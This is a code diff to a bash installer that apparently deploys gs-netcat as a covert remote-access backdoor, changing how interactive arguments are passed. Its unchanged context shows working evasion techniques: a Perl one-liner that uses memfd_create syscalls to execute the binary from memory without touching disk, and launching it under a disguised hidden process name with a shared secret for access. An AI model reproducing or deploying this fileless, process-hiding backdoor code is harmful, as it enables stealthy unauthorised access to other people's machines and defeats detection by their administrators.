@@ -2075,7 +2075,7 @@ gs_access() {
 	local ret
 	GS_SECRET="${S}"
 
-	GS_CONFIG_READ=0 GS_SECRET="${GS_SECRET}" "${DSTBIN_EXEC_ARR[@]}" -i
+	GS_CONFIG_READ=0 GS_SECRET="${GS_SECRET}" GS_ARGS="-i${GS_ARGS:+ $GS_ARGS}" "${DSTBIN_EXEC_ARR[@]}"
 	ret=$?
 
 	# no need to use xrm/xrmdir because TS was recorded already on creation.
@@ -2106,7 +2106,7 @@ gs_access_memexec() {
 	fi
 
 	DEBUGF "Attempting memexec on $SRC_PKG"
-	GS_CONFIG_READ=0 GS_SECRET="$S" GS_ARGS="-i" perl '-efor(319,279){($f=syscall$_,$",1)>0&&last};open($o,">&=".$f);open($p,"-|","'"${cmd_str}"'");print$o(<$p>);exec{"/proc/$$/fd/$f"}gs-netcat,@ARGV' -- "${ORIG_ARGS[@]}" && exit
+	GS_CONFIG_READ=0 GS_SECRET="$S" GS_ARGS="-i${GS_ARGS:+ $GS_ARGS}" perl '-efor(319,279){($f=syscall$_,$",1)>0&&last};open($o,">&=".$f);open($p,"-|","'"${cmd_str}"'");print$o(<$p>);exec{"/proc/$$/fd/$f"}gs-netcat,@ARGV' -- "${ORIG_ARGS[@]}" && exit
 	ret="$?"
 	[ $ret -eq 61 ] && { GS_SECRET="${S}"; gs_access_fail_exit; }
 	WARN "Could not execute in memory. Try ${CDC}GS_NOMEMEXEC=1${CN}."
@@ -2122,12 +2122,12 @@ test_dstbin()
 
 	# Try to execute the binary
 	unset ERR_LOG
-	GS_OUT=$(GS_CONFIG_READ=0 "${DSTBIN_EXEC_ARR[@]}" -g 2>/dev/null)
+	GS_OUT=$(GS_ARGS='' GS_CONFIG_READ=0 "${DSTBIN_EXEC_ARR[@]}" -g 2>/dev/null)
 	ret=$?
 	[[ -z "$GS_OUT" ]] && {
 		# 126 - Exec format error
 		FAIL_OUT
-		ERR_LOG="$(GS_CONFIG_READ=0 "${DSTBIN_EXEC_ARR[@]}" -g 2>&1 1>/dev/null)"
+		ERR_LOG="$(GS_ARGS='' GS_CONFIG_READ=0 "${DSTBIN_EXEC_ARR[@]}" -g 2>&1 1>/dev/null)"
 		WARN_EXECFAIL_SET "$ret" "wrong binary"
 		return
 	}
@@ -2435,7 +2435,6 @@ if [[ -z "$S" ]]; then
 
 	GS_SECRET="${GS_SECRET_X}"
 fi
-
 
 STARTING_STR="Starting ${CB}${BIN_HIDDEN_NAME}${CN} as hidden process ${CDC}${PROC_HIDDEN_NAME}${CN}"
 install "$OSARCH" "$SRC_PKG"
